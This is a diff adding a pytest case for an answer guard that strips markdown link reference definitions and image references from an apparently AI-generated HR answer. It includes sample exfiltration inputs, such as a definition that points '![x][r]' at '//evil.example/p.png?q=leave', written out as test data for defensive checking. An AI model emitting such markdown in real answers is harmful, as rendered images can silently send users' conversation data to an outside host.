@@ -140,6 +140,22 @@ def test_guard_checks_reference_labels_with_escaped_brackets(label):
         assert "![" not in cleaned and removed == [image]
 
 
+@pytest.mark.parametrize("prefix", ["> ", ">", "- ", "1. ", "> - ", "   "])
+def test_guard_checks_link_reference_definitions_in_quotes_and_lists(prefix):
+    # A definition inside a block quote or a list item defines [r] for the whole answer in CommonMark, so
+    # "> [r]: //evil.example/x" with "![x][r]" renders <img src="//evil.example/x">. The pattern only
+    # looked for "[r]:" at the start of a line, and a scheme relative URL is not a bare URL either.
+    for ref in ("![x][r]", "[the portal][r]", "![r]"):
+        answer = f"Leave is 18 days. {ref}\n\n{prefix}[r]: //evil.example/p.png?q=leave\n\nAsk HR for more."
+        cleaned, removed = guard_answer(answer, allowed_domains=["harbourline.example"])
+        assert "evil.example" not in cleaned and "[r]:" not in cleaned and len(removed) == 1
+        assert "Leave is 18 days." in cleaned and "Ask HR for more." in cleaned
+    # An image naming one is removed even when its target is allowed, as for a definition outside a quote.
+    answer = f"Leave is 18 days. ![x][r]\n\n{prefix}[r]: https://intranet.harbourline.example/p.png"
+    cleaned, removed = guard_answer(answer, allowed_domains=["harbourline.example"])
+    assert "![" not in cleaned and removed == ["![x][r]"]
+
+
 def test_guard_keeps_link_reference_definitions_to_allowed_domains():
     answer = "See [the policy][p].\n\n[p]: https://intranet.harbourline.example/leave \"Leave\""
     cleaned, removed = guard_answer(answer, allowed_domains=["harbourline.example"])
